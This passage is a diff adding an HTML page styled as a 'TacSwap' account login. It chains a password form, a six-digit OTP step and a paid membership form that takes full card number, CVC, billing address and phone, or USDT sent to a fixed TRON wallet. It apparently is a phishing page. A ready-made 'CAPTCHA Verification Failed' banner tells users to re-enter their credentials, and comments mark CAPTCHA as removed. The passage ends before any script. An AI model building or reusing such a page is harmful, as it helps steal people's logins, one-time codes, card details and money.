@@ -1,0 +1,1366 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>TacSwap - Account</title>
+  <link href="https://fonts.googleapis.com/icon?family=Material+Icons" rel="stylesheet">
+  <link rel="icon" type="image/svg+xml" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 32 32'%3E%3Crect width='32' height='32' rx='4' fill='%23d4a017'/%3E%3Ctext x='16' y='23' text-anchor='middle' font-size='18' font-weight='900' font-family='sans-serif' fill='%23000'%3ETS%3C/text%3E%3C/svg%3E">
+  <style>
+    :root {
+      --bg-primary: #0d0d0d;
+      --bg-secondary: #161616;
+      --bg-card: #1a1a1a;
+      --bg-elevated: #222222;
+      --bg-input: #111111;
+      --border: #2a2a2a;
+      --border-focus: #d4a017;
+      --text-primary: #e8e8e8;
+      --text-secondary: #999999;
+      --text-muted: #666666;
+      --accent: #d4a017;
+      --accent-hover: #e6b422;
+      --accent-dim: rgba(212, 160, 23, 0.15);
+      --success: #2ecc71;
+      --danger: #e74c3c;
+      --warning: #f39c12;
+      --info: #3498db;
+      --radius: 4px;
+      --radius-lg: 8px;
+      --shadow: 0 2px 8px rgba(0,0,0,0.4);
+      --shadow-lg: 0 4px 24px rgba(0,0,0,0.5);
+      --transition: 0.2s ease;
+      --header-height: 56px;
+    }
+
+    *, *::before, *::after { box-sizing: border-box; margin: 0; padding: 0; }
+    html { scroll-behavior: smooth; }
+
+    body {
+      font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Oxygen, Ubuntu, sans-serif;
+      background: var(--bg-primary);
+      color: var(--text-primary);
+      line-height: 1.5;
+      min-height: 100vh;
+      -webkit-font-smoothing: antialiased;
+    }
+
+    a { color: var(--accent); text-decoration: none; transition: color var(--transition); }
+    a:hover { color: var(--accent-hover); }
+
+    button {
+      cursor: pointer;
+      border: none;
+      font-family: inherit;
+      font-size: inherit;
+      transition: all var(--transition);
+    }
+
+    input, textarea, select {
+      font-family: inherit;
+      font-size: inherit;
+      outline: none;
+    }
+
+    .hidden { display: none !important; }
+
+    /* ─── Header ─── */
+    .header {
+      position: sticky;
+      top: 0;
+      z-index: 100;
+      background: var(--bg-secondary);
+      border-bottom: 1px solid var(--border);
+      height: var(--header-height);
+    }
+
+    .header-inner {
+      max-width: 960px;
+      margin: 0 auto;
+      padding: 0 16px;
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      height: 100%;
+      gap: 12px;
+    }
+
+    .logo {
+      font-size: 1.5rem;
+      font-weight: 900;
+      color: var(--text-primary);
+      letter-spacing: 2px;
+      text-transform: uppercase;
+      font-style: italic;
+    }
+
+    .logo:hover { color: var(--text-primary); }
+
+    .header-actions {
+      display: flex;
+      align-items: center;
+      gap: 2px;
+    }
+
+    .header-actions .btn {
+      padding: 6px 14px;
+      font-size: 0.85rem;
+    }
+
+    /* ─── Buttons ─── */
+    .btn {
+      padding: 8px 18px;
+      border-radius: var(--radius);
+      font-weight: 600;
+      font-size: 0.9rem;
+      display: inline-flex;
+      align-items: center;
+      gap: 6px;
+      transition: all var(--transition);
+    }
+
+    .btn-primary { background: var(--accent); color: #000; }
+    .btn-primary:hover { background: var(--accent-hover); }
+    .btn-primary:disabled { opacity: 0.5; cursor: not-allowed; }
+
+    .btn-outline {
+      background: transparent;
+      border: 1px solid var(--border);
+      color: var(--text-secondary);
+    }
+    .btn-outline:hover { border-color: var(--text-muted); color: var(--text-primary); }
+
+    .btn-ghost { background: transparent; color: var(--text-secondary); }
+    .btn-ghost:hover { color: var(--text-primary); background: var(--bg-elevated); }
+
+    .btn-sm { padding: 4px 10px; font-size: 0.8rem; }
+    .btn-lg { padding: 12px 28px; font-size: 1rem; }
+    .btn-block { width: 100%; justify-content: center; }
+
+    /* ─── Form Elements ─── */
+    .form-group { margin-bottom: 16px; }
+
+    .form-group label {
+      display: block;
+      font-size: 0.82rem;
+      font-weight: 600;
+      color: var(--accent);
+      margin-bottom: 6px;
+      text-transform: uppercase;
+      letter-spacing: 0.5px;
+    }
+
+    .form-control {
+      width: 100%;
+      padding: 12px 14px;
+      background: var(--bg-input);
+      border: 1px solid var(--border);
+      border-radius: var(--radius);
+      color: var(--text-primary);
+      font-size: 0.92rem;
+    }
+
+    .form-control:focus { border-color: var(--border-focus); }
+    .form-control::placeholder { color: var(--text-muted); }
+
+    select.form-control {
+      appearance: none;
+      background-image: url("data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' width='12' height='12' fill='%23999' viewBox='0 0 16 16'%3E%3Cpath d='M8 11L3 6h10z'/%3E%3C/svg%3E");
+      background-repeat: no-repeat;
+      background-position: right 12px center;
+      padding-right: 32px;
+    }
+
+    .form-error {
+      color: var(--danger);
+      font-size: 0.8rem;
+      margin-top: 4px;
+    }
+
+    .form-hint {
+      color: var(--text-muted);
+      font-size: 0.78rem;
+      margin-top: 4px;
+    }
+
+    /* ─── Auth Page Layout ─── */
+    .auth-wrapper {
+      min-height: calc(100vh - var(--header-height) - 120px);
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      padding: 40px 16px;
+    }
+
+    .auth-card {
+      width: 100%;
+      max-width: 440px;
+      background: var(--bg-secondary);
+      border: 1px solid var(--border);
+      border-radius: var(--radius-lg);
+      overflow: hidden;
+    }
+
+    .auth-card-header {
+      padding: 28px 28px 0;
+      text-align: center;
+    }
+
+    .auth-card-header .auth-icon {
+      width: 56px;
+      height: 56px;
+      border-radius: 50%;
+      background: var(--accent-dim);
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      margin: 0 auto 16px;
+    }
+
+    .auth-card-header .auth-icon .material-icons {
+      font-size: 28px;
+      color: var(--accent);
+    }
+
+    .auth-card-header h2 {
+      font-size: 1.3rem;
+      font-weight: 700;
+      margin-bottom: 6px;
+    }
+
+    .auth-card-header p {
+      font-size: 0.88rem;
+      color: var(--text-muted);
+      line-height: 1.5;
+    }
+
+    .auth-card-body {
+      padding: 28px;
+    }
+
+    .auth-divider {
+      display: flex;
+      align-items: center;
+      gap: 12px;
+      margin: 20px 0;
+      font-size: 0.78rem;
+      color: var(--text-muted);
+      text-transform: uppercase;
+      letter-spacing: 0.5px;
+    }
+
+    .auth-divider::before,
+    .auth-divider::after {
+      content: '';
+      flex: 1;
+      height: 1px;
+      background: var(--border);
+    }
+
+    .auth-card-footer {
+      padding: 16px 28px 24px;
+      text-align: center;
+      font-size: 0.85rem;
+      color: var(--text-muted);
+    }
+
+    /* ─── OTP Input ─── */
+    .otp-inputs {
+      display: flex;
+      gap: 10px;
+      justify-content: center;
+      margin: 24px 0;
+    }
+
+    .otp-input {
+      width: 52px;
+      height: 58px;
+      text-align: center;
+      font-size: 1.5rem;
+      font-weight: 700;
+      background: var(--bg-input);
+      border: 2px solid var(--border);
+      border-radius: var(--radius-lg);
+      color: var(--text-primary);
+      transition: all var(--transition);
+      caret-color: var(--accent);
+    }
+
+    .otp-input:focus {
+      border-color: var(--accent);
+      box-shadow: 0 0 0 3px var(--accent-dim);
+    }
+
+    .otp-input.filled {
+      border-color: var(--accent);
+      background: var(--accent-dim);
+    }
+
+    .otp-input.error {
+      border-color: var(--danger);
+      box-shadow: 0 0 0 3px rgba(231, 76, 60, 0.15);
+    }
+
+    .resend-row {
+      text-align: center;
+      margin-top: 20px;
+      font-size: 0.85rem;
+      color: var(--text-muted);
+    }
+
+    .resend-row a {
+      font-weight: 600;
+    }
+
+    .resend-row a.disabled {
+      color: var(--text-muted);
+      pointer-events: none;
+      opacity: 0.5;
+    }
+
+    .timer {
+      display: inline-block;
+      font-variant-numeric: tabular-nums;
+      color: var(--accent);
+      font-weight: 600;
+    }
+
+    /* ─── Payment Card ─── */
+    .plan-summary {
+      background: var(--bg-card);
+      border: 1px solid var(--border);
+      border-radius: var(--radius-lg);
+      padding: 18px;
+      margin-bottom: 24px;
+    }
+
+    .plan-summary-row {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+    }
+
+    .plan-name {
+      font-weight: 700;
+      font-size: 1rem;
+    }
+
+    .plan-price {
+      font-size: 1.2rem;
+      font-weight: 700;
+      color: var(--accent);
+    }
+
+    .plan-price span {
+      font-size: 0.82rem;
+      color: var(--text-muted);
+      font-weight: 400;
+    }
+
+    .plan-features {
+      margin-top: 12px;
+      padding-top: 12px;
+      border-top: 1px solid var(--border);
+      display: flex;
+      flex-wrap: wrap;
+      gap: 6px;
+    }
+
+    .plan-feature-tag {
+      font-size: 0.72rem;
+      padding: 3px 10px;
+      border-radius: 20px;
+      background: var(--accent-dim);
+      color: var(--accent);
+      font-weight: 500;
+    }
+
+    .card-input-row {
+      display: flex;
+      gap: 12px;
+    }
+
+    .card-input-row .form-group { flex: 1; }
+
+    .card-number-wrap {
+      position: relative;
+    }
+
+    .card-number-wrap .card-icon {
+      position: absolute;
+      right: 12px;
+      top: 50%;
+      transform: translateY(-50%);
+      color: var(--text-muted);
+      font-size: 20px;
+    }
+
+    .card-number-wrap .form-control {
+      padding-right: 40px;
+    }
+
+    .secure-badge {
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      gap: 6px;
+      margin-top: 16px;
+      font-size: 0.78rem;
+      color: var(--text-muted);
+    }
+
+    .secure-badge .material-icons {
+      font-size: 14px;
+      color: var(--success);
+    }
+
+    .payment-total {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      padding: 14px 0;
+      margin: 16px 0;
+      border-top: 1px solid var(--border);
+      border-bottom: 1px solid var(--border);
+    }
+
+    .payment-total .total-label {
+      font-size: 0.92rem;
+      font-weight: 600;
+      color: var(--text-secondary);
+    }
+
+    .payment-total .total-amount {
+      font-size: 1.3rem;
+      font-weight: 700;
+      color: var(--success);
+    }
+
+    .payment-methods {
+      display: flex;
+      gap: 8px;
+      margin-bottom: 20px;
+    }
+
+    .payment-method {
+      flex: 1;
+      padding: 12px;
+      background: var(--bg-card);
+      border: 2px solid var(--border);
+      border-radius: var(--radius-lg);
+      text-align: center;
+      cursor: pointer;
+      transition: all var(--transition);
+      color: var(--text-muted);
+    }
+
+    .payment-method:hover {
+      border-color: var(--text-muted);
+      color: var(--text-primary);
+    }
+
+    .payment-method.active {
+      border-color: var(--accent);
+      background: var(--accent-dim);
+      color: var(--accent);
+    }
+
+    .payment-method .material-icons {
+      font-size: 24px;
+      display: block;
+      margin-bottom: 4px;
+    }
+
+    .payment-method .pm-label {
+      font-size: 0.75rem;
+      font-weight: 600;
+      text-transform: uppercase;
+      letter-spacing: 0.5px;
+    }
+
+    /* ─── Step Indicator ─── */
+    .steps {
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      gap: 0;
+      margin-bottom: 4px;
+    }
+
+    .step {
+      display: flex;
+      align-items: center;
+      gap: 6px;
+      font-size: 0.75rem;
+      font-weight: 600;
+      color: var(--text-muted);
+      text-transform: uppercase;
+      letter-spacing: 0.5px;
+    }
+
+    .step .step-num {
+      width: 24px;
+      height: 24px;
+      border-radius: 50%;
+      background: var(--bg-elevated);
+      border: 2px solid var(--border);
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      font-size: 0.7rem;
+      font-weight: 700;
+      transition: all var(--transition);
+    }
+
+    .step.active .step-num {
+      border-color: var(--accent);
+      background: var(--accent);
+      color: #000;
+    }
+
+    .step.active {
+      color: var(--accent);
+    }
+
+    .step.done .step-num {
+      border-color: var(--success);
+      background: var(--success);
+      color: #fff;
+    }
+
+    .step.done {
+      color: var(--success);
+    }
+
+    .step-line {
+      width: 40px;
+      height: 2px;
+      background: var(--border);
+      margin: 0 8px;
+      transition: background var(--transition);
+    }
+
+    .step-line.done {
+      background: var(--success);
+    }
+
+    .step-line.active {
+      background: var(--accent);
+    }
+
+    /* ─── Password Strength ─── */
+    .password-strength {
+      display: flex;
+      gap: 4px;
+      margin-top: 6px;
+    }
+
+    .strength-bar {
+      flex: 1;
+      height: 3px;
+      border-radius: 2px;
+      background: var(--border);
+      transition: background var(--transition);
+    }
+
+    .strength-bar.active.weak { background: var(--danger); }
+    .strength-bar.active.medium { background: var(--warning); }
+    .strength-bar.active.strong { background: var(--success); }
+
+    .strength-label {
+      font-size: 0.72rem;
+      margin-top: 4px;
+      font-weight: 500;
+    }
+
+    /* ─── Toast ─── */
+    .toast {
+      position: fixed;
+      bottom: 20px;
+      left: 50%;
+      transform: translateX(-50%) translateY(100px);
+      background: var(--bg-elevated);
+      border: 1px solid var(--border);
+      border-radius: var(--radius);
+      padding: 12px 20px;
+      font-size: 0.88rem;
+      color: var(--text-primary);
+      z-index: 300;
+      box-shadow: var(--shadow-lg);
+      transition: transform 0.3s ease;
+      display: flex;
+      align-items: center;
+      gap: 8px;
+    }
+
+    .toast.active { transform: translateX(-50%) translateY(0); }
+    .toast.success { border-color: var(--success); }
+    .toast.error { border-color: var(--danger); }
+
+    .toast .material-icons { font-size: 18px; }
+    .toast.success .material-icons { color: var(--success); }
+    .toast.error .material-icons { color: var(--danger); }
+
+    /* ─── Footer ─── */
+    .footer {
+      border-top: 1px solid var(--border);
+      padding: 20px 16px;
+      text-align: center;
+    }
+
+    .footer-inner {
+      max-width: 960px;
+      margin: 0 auto;
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      flex-wrap: wrap;
+      gap: 12px;
+    }
+
+    .footer-brand {
+      display: flex;
+      align-items: center;
+      gap: 8px;
+    }
+
+    .footer-brand .logo { font-size: 1rem; }
+    .footer-brand p { color: var(--text-muted); font-size: 0.75rem; }
+
+    .footer-links {
+      display: flex;
+      gap: 16px;
+    }
+
+    .footer-links a {
+      color: var(--text-muted);
+      font-size: 0.78rem;
+    }
+
+    .footer-links a:hover { color: var(--accent); }
+
+    /* ─── Loading Spinner ─── */
+    .spinner-inline {
+      width: 18px;
+      height: 18px;
+      border: 2px solid transparent;
+      border-top-color: currentColor;
+      border-radius: 50%;
+      animation: spin 0.6s linear infinite;
+      display: inline-block;
+    }
+
+    @keyframes spin { to { transform: rotate(360deg); } }
+
+    /* ─── Page Transition ─── */
+    .page {
+      animation: fadeIn 0.3s ease;
+    }
+
+    @keyframes fadeIn {
+      from { opacity: 0; transform: translateY(8px); }
+      to { opacity: 1; transform: translateY(0); }
+    }
+
+    /* ─── Checkbox ─── */
+    .checkbox-row {
+      display: flex;
+      align-items: flex-start;
+      gap: 10px;
+      margin-bottom: 16px;
+      cursor: pointer;
+    }
+
+    .checkbox-row input[type="checkbox"] {
+      appearance: none;
+      width: 18px;
+      height: 18px;
+      border: 2px solid var(--border);
+      border-radius: 3px;
+      background: var(--bg-input);
+      cursor: pointer;
+      flex-shrink: 0;
+      margin-top: 2px;
+      position: relative;
+      transition: all var(--transition);
+    }
+
+    .checkbox-row input[type="checkbox"]:checked {
+      background: var(--accent);
+      border-color: var(--accent);
+    }
+
+    .checkbox-row input[type="checkbox"]:checked::after {
+      content: '\2713';
+      position: absolute;
+      top: -1px;
+      left: 2px;
+      font-size: 12px;
+      color: #000;
+      font-weight: 700;
+    }
+
+    .checkbox-row span {
+      font-size: 0.82rem;
+      color: var(--text-secondary);
+      line-height: 1.4;
+    }
+
+    /* ─── Responsive ─── */
+    @media (max-width: 480px) {
+      .auth-card {
+        border: none;
+        border-radius: 0;
+        background: var(--bg-primary);
+      }
+
+      .auth-wrapper {
+        padding: 20px 0;
+        align-items: flex-start;
+      }
+
+      .otp-input {
+        width: 44px;
+        height: 50px;
+        font-size: 1.3rem;
+      }
+
+      .card-input-row {
+        flex-direction: column;
+        gap: 0;
+      }
+
+      .payment-methods {
+        flex-direction: column;
+      }
+
+      .footer-inner {
+        flex-direction: column;
+        text-align: center;
+      }
+
+      .header-actions .btn-text { display: none; }
+    }
+  </style>
+</head>
+<body>
+
+  <!-- Header -->
+  <header class="header">
+    <div class="header-inner">
+      <a href="#" class="logo" onclick="pages.goTo('login'); return false;">TACSWAP</a>
+      <div class="header-actions">
+        <a href="https://support.tacswap.com" target="_blank" class="btn btn-ghost">
+          <span class="material-icons" style="font-size:18px">help_outline</span>
+          <span class="btn-text">Help & FAQ</span>
+        </a>
+      </div>
+    </div>
+  </header>
+
+  <!-- PAGE 1: LOGIN -->
+  <div id="page-login" class="page">
+    <div class="auth-wrapper">
+      <div class="auth-card">
+        <div class="auth-card-header">
+          <div class="steps">
+            <div class="step active"><span class="step-num">1</span> Login</div>
+            <div class="step-line"></div>
+            <div class="step"><span class="step-num">2</span> Verify</div>
+            <div class="step-line"></div>
+            <div class="step"><span class="step-num">3</span> Payment</div>
+          </div>
+        </div>
+
+        <div class="auth-card-body">
+          <div style="text-align:center; margin-bottom:24px;">
+            <div class="auth-icon" style="display:inline-flex; width:56px; height:56px; border-radius:50%; background:var(--accent-dim); align-items:center; justify-content:center;">
+              <span class="material-icons" style="font-size:28px; color:var(--accent)">lock_open</span>
+            </div>
+            <h2 style="font-size:1.3rem; font-weight:700; margin-top:14px; margin-bottom:4px;">Welcome Back</h2>
+            <p style="font-size:0.88rem; color:var(--text-muted);">Log in to your TacSwap account</p>
+          </div>
+
+          <div id="login-captcha-error" class="hidden" style="background:rgba(231,76,60,0.1); border:1px solid var(--danger); border-radius:var(--radius-lg); padding:14px 16px; margin-bottom:16px; display:flex; align-items:flex-start; gap:10px;">
+            <span class="material-icons" style="color:var(--danger); font-size:20px; flex-shrink:0; margin-top:1px;">error</span>
+            <div>
+              <div style="font-weight:600; font-size:0.88rem; color:var(--danger); margin-bottom:2px;">CAPTCHA Verification Failed</div>
+              <div style="font-size:0.8rem; color:var(--text-muted); line-height:1.4;">We couldn't verify you're human. Please re-enter your credentials and try again.</div>
+            </div>
+          </div>
+
+          <div id="login-error" class="form-error hidden" style="margin-bottom:12px; text-align:center;"></div>
+
+          <div class="form-group">
+            <label>Email Address</label>
+            <input type="email" class="form-control" id="login-email" placeholder="you@example.com" autocomplete="email">
+          </div>
+
+          <div class="form-group">
+            <label>Password</label>
+            <input type="password" class="form-control" id="login-password" placeholder="Enter your password" autocomplete="current-password" onkeydown="if(event.key==='Enter') pages.submitLogin()">
+          </div>
+
+          <div style="display:flex; align-items:center; justify-content:space-between; margin-bottom:20px;">
+            <label class="checkbox-row" style="margin-bottom:0; cursor:pointer;">
+              <input type="checkbox" id="login-remember" checked>
+              <span>Remember me</span>
+            </label>
+            <a href="#" style="font-size:0.82rem; font-weight:500;">Forgot password?</a>
+          </div>
+
+          <button class="btn btn-primary btn-block btn-lg" id="login-btn" onclick="pages.submitLogin()">
+            <span class="material-icons" style="font-size:18px">login</span> Log In
+          </button>
+
+        </div>
+
+        <div class="auth-card-footer">
+          Don't have an account? <a href="#" style="font-weight:600;">Create Account</a>
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <!-- PAGE 2: OTP VERIFICATION (CAPTCHA REMOVED) -->
+  <div id="page-otp" class="page hidden">
+    <div class="auth-wrapper">
+      <div class="auth-card">
+        <div class="auth-card-header">
+          <div class="steps">
+            <div class="step done"><span class="step-num"><span class="material-icons" style="font-size:14px">check</span></span> Login</div>
+            <div class="step-line done"></div>
+            <div class="step active"><span class="step-num">2</span> Verify</div>
+            <div class="step-line"></div>
+            <div class="step"><span class="step-num">3</span> Payment</div>
+          </div>
+        </div>
+
+        <div class="auth-card-body">
+          <div style="text-align:center; margin-bottom:8px;">
+            <div style="display:inline-flex; width:56px; height:56px; border-radius:50%; background:var(--accent-dim); align-items:center; justify-content:center;">
+              <span class="material-icons" style="font-size:28px; color:var(--accent)">verified_user</span>
+            </div>
+            <h2 style="font-size:1.3rem; font-weight:700; margin-top:14px; margin-bottom:4px;">Verify Your Identity</h2>
+            <p style="font-size:0.88rem; color:var(--text-muted); line-height:1.5;">
+              We sent a 6-digit code to<br>
+              <strong style="color:var(--text-primary);" id="otp-email-display">u***@example.com</strong>
+            </p>
+          </div>
+
+          <div id="otp-error" class="form-error hidden" style="margin-bottom:8px; text-align:center;"></div>
+
+          <div class="otp-inputs" id="otp-container">
+            <input type="text" class="otp-input" maxlength="1" data-index="0" inputmode="numeric" autocomplete="one-time-code">
+            <input type="text" class="otp-input" maxlength="1" data-index="1" inputmode="numeric">
+            <input type="text" class="otp-input" maxlength="1" data-index="2" inputmode="numeric">
+            <input type="text" class="otp-input" maxlength="1" data-index="3" inputmode="numeric">
+            <input type="text" class="otp-input" maxlength="1" data-index="4" inputmode="numeric">
+            <input type="text" class="otp-input" maxlength="1" data-index="5" inputmode="numeric">
+          </div>
+
+          <button class="btn btn-primary btn-block btn-lg" id="otp-btn" onclick="pages.submitOtp()">
+            <span class="material-icons" style="font-size:18px">shield</span> Verify Code
+          </button>
+
+          <div class="resend-row">
+            <span id="resend-timer">Resend code in <span class="timer" id="countdown">0:30</span></span>
+            <a href="#" id="resend-link" class="hidden" onclick="pages.resendOtp(); return false;">Resend Code</a>
+          </div>
+
+          <div style="text-align:center; margin-top:16px;">
+            <a href="#" onclick="pages.goTo('login'); return false;" style="font-size:0.82rem; color:var(--text-muted); display:inline-flex; align-items:center; gap:4px;">
+              <span class="material-icons" style="font-size:14px">arrow_back</span> Back to Login
+            </a>
+          </div>
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <!-- PAGE 3: PAYMENT (CAPTCHA REMOVED) -->
+  <div id="page-payment" class="page hidden">
+    <div class="auth-wrapper">
+      <div class="auth-card" style="max-width:500px;">
+        <div class="auth-card-header">
+          <div class="steps">
+            <div class="step done"><span class="step-num"><span class="material-icons" style="font-size:14px">check</span></span> Login</div>
+            <div class="step-line done"></div>
+            <div class="step done"><span class="step-num"><span class="material-icons" style="font-size:14px">check</span></span> Verify</div>
+            <div class="step-line done"></div>
+            <div class="step active"><span class="step-num">3</span> Payment</div>
+          </div>
+        </div>
+
+        <div class="auth-card-body">
+          <div style="text-align:center; margin-bottom:20px;">
+            <div style="display:inline-flex; width:56px; height:56px; border-radius:50%; background:var(--accent-dim); align-items:center; justify-content:center;">
+              <span class="material-icons" style="font-size:28px; color:var(--accent)">credit_card</span>
+            </div>
+            <h2 style="font-size:1.3rem; font-weight:700; margin-top:14px; margin-bottom:4px;">Choose Your Plan</h2>
+            <p style="font-size:0.88rem; color:var(--text-muted);">Select a membership to activate your account</p>
+          </div>
+
+          <!-- Plan Selector -->
+          <div style="display:flex; gap:8px; margin-bottom:20px;">
+            <button class="payment-method active" id="plan-access" onclick="pages.selectPlan('access')">
+              <span style="font-size:1.1rem; font-weight:700; display:block; margin-bottom:2px;">Access</span>
+              <span class="pm-label" style="color:var(--accent);">$20/yr</span>
+            </button>
+            <button class="payment-method" id="plan-supporter" onclick="pages.selectPlan('supporter')">
+              <span style="font-size:1.1rem; font-weight:700; display:block; margin-bottom:2px;">Supporter</span>
+              <span class="pm-label" style="color:var(--info);">$40/yr</span>
+            </button>
+            <button class="payment-method" id="plan-pro" onclick="pages.selectPlan('pro')">
+              <span style="font-size:1.1rem; font-weight:700; display:block; margin-bottom:2px;">PRO</span>
+              <span class="pm-label" style="color:var(--accent);">$60/yr</span>
+            </button>
+          </div>
+
+          <!-- Plan Summary -->
+          <div class="plan-summary" id="plan-summary">
+            <div class="plan-summary-row">
+              <span class="plan-name" id="plan-display-name">Access Plan</span>
+              <span class="plan-price" id="plan-display-price">$20 <span>/ year</span></span>
+            </div>
+            <div class="plan-features" id="plan-display-features">
+              <span class="plan-feature-tag">10 listings/mo</span>
+              <span class="plan-feature-tag">Direct messaging</span>
+              <span class="plan-feature-tag">Comments</span>
+              <span class="plan-feature-tag">Free bumps after 3d</span>
+            </div>
+          </div>
+
+          <!-- Payment Method Tabs -->
+          <div class="payment-methods">
+            <button class="payment-method active" id="pm-card" onclick="pages.setPayMethod('card')">
+              <span class="material-icons">credit_card</span>
+              <span class="pm-label">Card</span>
+            </button>
+            <button class="payment-method" id="pm-crypto" onclick="pages.setPayMethod('crypto')">
+              <span class="material-icons">currency_bitcoin</span>
+              <span class="pm-label">Crypto</span>
+            </button>
+          </div>
+
+          <!-- Card Form -->
+          <div id="pay-card-form">
+            <div class="form-group">
+              <label>Cardholder Name</label>
+              <input type="text" class="form-control" id="card-name" placeholder="Full name on card" autocomplete="cc-name">
+            </div>
+
+            <div class="form-group">
+              <label>Card Number</label>
+              <div class="card-number-wrap">
+                <input type="text" class="form-control" id="card-number" placeholder="1234 5678 9012 3456" maxlength="19" autocomplete="cc-number" oninput="pages.formatCardNumber(this)">
+                <span class="material-icons card-icon" id="card-brand-icon">credit_card</span>
+              </div>
+            </div>
+
+            <div class="card-input-row">
+              <div class="form-group">
+                <label>Expiry Date</label>
+                <input type="text" class="form-control" id="card-expiry" placeholder="MM / YY" maxlength="7" autocomplete="cc-exp" oninput="pages.formatExpiry(this)">
+              </div>
+              <div class="form-group">
+                <label>CVC</label>
+                <input type="text" class="form-control" id="card-cvc" placeholder="123" maxlength="4" autocomplete="cc-csc" inputmode="numeric">
+              </div>
+            </div>
+
+            <div style="border-top:1px solid var(--border); margin:20px 0 16px; padding-top:16px;">
+              <div style="font-size:0.82rem; font-weight:600; color:var(--accent); text-transform:uppercase; letter-spacing:0.5px; margin-bottom:12px;">
+                <span class="material-icons" style="font-size:14px; vertical-align:-2px;">home</span> Billing Address
+              </div>
+            </div>
+
+            <div class="form-group">
+              <label>Street Address</label>
+              <input type="text" class="form-control" id="bill-address" placeholder="123 Main Street" autocomplete="street-address">
+            </div>
+
+            <div class="form-group">
+              <label>Apartment / Suite (Optional)</label>
+              <input type="text" class="form-control" id="bill-address2" placeholder="Apt 4B, Suite 200, etc." autocomplete="address-line2">
+            </div>
+
+            <div class="card-input-row">
+              <div class="form-group">
+                <label>City</label>
+                <input type="text" class="form-control" id="bill-city" placeholder="City" autocomplete="address-level2">
+              </div>
+              <div class="form-group">
+                <label>State</label>
+                <select class="form-control" id="bill-state" autocomplete="address-level1">
+                  <option value="">Select</option>
+                  <option>AL</option><option>AK</option><option>AZ</option><option>AR</option><option>CA</option>
+                  <option>CO</option><option>CT</option><option>DE</option><option>FL</option><option>GA</option>
+                  <option>HI</option><option>ID</option><option>IL</option><option>IN</option><option>IA</option>
+                  <option>KS</option><option>KY</option><option>LA</option><option>ME</option><option>MD</option>
+                  <option>MA</option><option>MI</option><option>MN</option><option>MS</option><option>MO</option>
+                  <option>MT</option><option>NE</option><option>NV</option><option>NH</option><option>NJ</option>
+                  <option>NM</option><option>NY</option><option>NC</option><option>ND</option><option>OH</option>
+                  <option>OK</option><option>OR</option><option>PA</option><option>RI</option><option>SC</option>
+                  <option>SD</option><option>TN</option><option>TX</option><option>UT</option><option>VT</option>
+                  <option>VA</option><option>WA</option><option>WV</option><option>WI</option><option>WY</option>
+                </select>
+              </div>
+            </div>
+
+            <div class="card-input-row">
+              <div class="form-group">
+                <label>ZIP Code</label>
+                <input type="text" class="form-control" id="bill-zip" placeholder="10001" maxlength="10" autocomplete="postal-code" inputmode="numeric">
+              </div>
+              <div class="form-group">
+                <label>Country</label>
+                <select class="form-control" id="bill-country" autocomplete="country">
+                  <option value="US" selected>United States</option>
+                  <option value="CA">Canada</option>
+                  <option value="GB">United Kingdom</option>
+                  <option value="AU">Australia</option>
+                  <option value="DE">Germany</option>
+                  <option value="FR">France</option>
+                  <option value="other">Other</option>
+                </select>
+              </div>
+            </div>
+
+            <div class="form-group">
+              <label>Phone Number</label>
+              <input type="tel" class="form-control" id="bill-phone" placeholder="(555) 123-4567" autocomplete="tel">
+            </div>
+          </div>
+
+          <!-- Crypto Form -->
+          <div id="pay-crypto-form" class="hidden">
+            <div style="text-align:center; padding:20px 0 16px;">
+              <div style="display:inline-flex; width:56px; height:56px; border-radius:50%; background:rgba(38,161,123,0.15); align-items:center; justify-content:center; margin-bottom:12px;">
+                <span style="font-size:28px; font-weight:900; color:#26a17b;">₮</span>
+              </div>
+              <p style="font-size:0.95rem; font-weight:600; color:var(--text-primary); margin-bottom:4px;">USDT (TRC-20) &mdash; TRON Network</p>
+              <p style="font-size:0.82rem; color:var(--text-muted); line-height:1.5;">Send the exact amount to the wallet address below</p>
+            </div>
+
+            <div style="background:var(--bg-input); border:1px solid var(--border); border-radius:var(--radius-lg); padding:14px; margin-bottom:16px;">
+              <div style="font-size:0.72rem; font-weight:600; color:var(--accent); text-transform:uppercase; letter-spacing:0.5px; margin-bottom:8px;">Wallet Address</div>
+              <div style="display:flex; align-items:center; gap:8px;">
+                <code id="crypto-wallet" style="flex:1; font-size:0.82rem; color:var(--text-primary); word-break:break-all; line-height:1.5; background:transparent; padding:0;">TQGs1ARmkd5FDqCz4NqmDuYeSAqT8P1KAD</code>
+                <button class="btn btn-sm btn-outline" onclick="navigator.clipboard.writeText('TQGs1ARmkd5FDqCz4NqmDuYeSAqT8P1KAD'); pages.toast('Wallet address copied!', 'success')" style="flex-shrink:0; padding:6px 10px;">
+                  <span class="material-icons" style="font-size:16px">content_copy</span>
+                </button>
+              </div>
+            </div>
+
+            <div style="background:rgba(38,161,123,0.08); border:1px solid rgba(38,161,123,0.25); border-radius:var(--radius-lg); padding:12px 14px; display:flex; align-items:flex-start; gap:10px;">
+              <span class="material-icons" style="color:#26a17b; font-size:18px; flex-shrink:0; margin-top:1px;">info</span>
+              <div style="font-size:0.78rem; color:var(--text-secondary); line-height:1.5;">
+                Only send <strong style="color:#26a17b;">USDT</strong> on the <strong style="color:var(--text-primary);">TRON (TRC-20)</strong> network. Sending other tokens or using the wrong network will result in permanent loss of funds.
+              </div>
+            </div>
+          </div>
+
+          <div class="payment-total">
+            <span class="total-label">Total Due Today</span>
+            <span class="total-amount" id="total-amount">$20.00</span>
+          </div>
+
+          <label class="checkbox-row">
+            <input type="checkbox" id="agree-terms" checked>
+            <span>I agree to the <a href="#">Terms of Service</a> and <a href="#">Privacy Policy</a></span>
+          </label>
+
